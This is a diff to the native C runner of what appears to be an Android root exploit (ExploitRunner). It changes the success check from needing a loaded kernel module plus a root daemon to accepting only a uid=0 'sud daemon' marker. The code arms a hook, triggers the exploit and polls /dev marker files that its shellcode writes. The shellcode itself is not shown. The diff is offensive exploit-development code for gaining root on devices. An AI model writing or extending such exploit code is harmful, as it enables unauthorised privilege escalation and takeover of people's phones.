@@ -786,8 +786,8 @@ Java_df_root_ExploitRunner_nativeRunAll(JNIEnv *env, jclass clz __attribute__((u
     REPORTLN("@phase native_hook_armed");
     /* Log before the checkpoint: reporting that exact phase releases the
      * Java property traffic and may fire the armed hook immediately. */
-    REPORTLN("* triggering...");
-    REPORTLN("@phase native_df_self_insmod");
+    REPORTLN("* triggering uid=0 partial daemon (df_self skipped)...");
+    REPORTLN("@phase native_partial_trigger");
     createOrphanProcess(reporter);
 
     static const struct {
@@ -800,20 +800,16 @@ Java_df_root_ExploitRunner_nativeRunAll(JNIEnv *env, jclass clz __attribute__((u
     } markers[] = {
         /* Check later-stage evidence first: a panic can arrive between two
          * polls. Keep only markers emitted by this build's shellcode. */
-        { "/dev/dfr0", "stage: insmod exit 0", "native_df_self_loaded", 4, -1, 0 },
-        { "/dev/dfr1", "stage: insmod exit NONZERO", "native_df_self_failed", 6, -1, 0 },
-        { "/dev/dfWB", "ko: zram writeback closed", "native_df_self_writeback", 3, -1, 0 },
         { "/dev/dfm0", "sud daemon serving", "native_daemon_ready", 5, -1, 0 },
         { "/dev/dfH", "hook: fired fresh this run", "native_hook_fired", 2, -1, 0 },
         { "/dev/df", "libc++: mutex acquired", "native_hook_mutex", 1, -1, 0 },
     };
     int seen[sizeof(markers)/sizeof(markers[0])] = {0};
     time_t t0 = time(NULL);
-    /* o1s: ko FIRST (dfr0), sud SECOND (dfm0). SUCCESS needs BOTH:
-     * ko without daemon = permissive only; daemon without ko = useless. */
-    int saw_dfm0 = 0, saw_dfr0 = 0, saw_dfwb = 0, insmod_failed = 0;
+    /* HZH4 partial route: df_self is deliberately not executed. dfm0 only
+     * completes the native wait; Java must still prove uid=0 with its probe. */
+    int saw_dfm0 = 0;
     int durable_rank = 0;
-
 
     for (int elapsed = 0; elapsed < 30000;) {
         /* No initial sleep: HZH4 0.3.6 rebooted after df but before the
@@ -835,22 +831,14 @@ Java_df_root_ExploitRunner_nativeRunAll(JNIEnv *env, jclass clz __attribute__((u
                 REPORTLN("@phase %s", markers[j].phase);
             }
             if (!strcmp(markers[j].path, "/dev/dfm0")) saw_dfm0 = 1;
-            if (!strcmp(markers[j].path, "/dev/dfr0")) saw_dfr0 = 1;
-            if (!strcmp(markers[j].path, "/dev/dfr1")) insmod_failed = 1;
-            if (!strcmp(markers[j].path, "/dev/dfWB")) saw_dfwb = 1;
             if (markers[j].rc >= 0 && strcmp(markers[j].path, "/dev/dfm0")) {
                 rc = markers[j].rc;
                 goto done;
             }
         }
-        if (insmod_failed) {
-            rc = 3;
-            goto done;
-        }
-        if (saw_dfm0 && saw_dfr0) {
+        if (saw_dfm0) {
             rc = 0;
-            REPORTLN("***SUCCESS*** (daemon + ko confirmed, wb-closed: %s)",
-                     saw_dfwb ? "YES" : "NO");
+            REPORTLN("***DAEMON MARKER*** (dfm0; Java uid=0 probe required; no df_self/KernelSU)");
             if (!g_fast_mode) {
                 int sec;
                 for (sec = 0; sec < 300 && !g_window_close; sec++) {
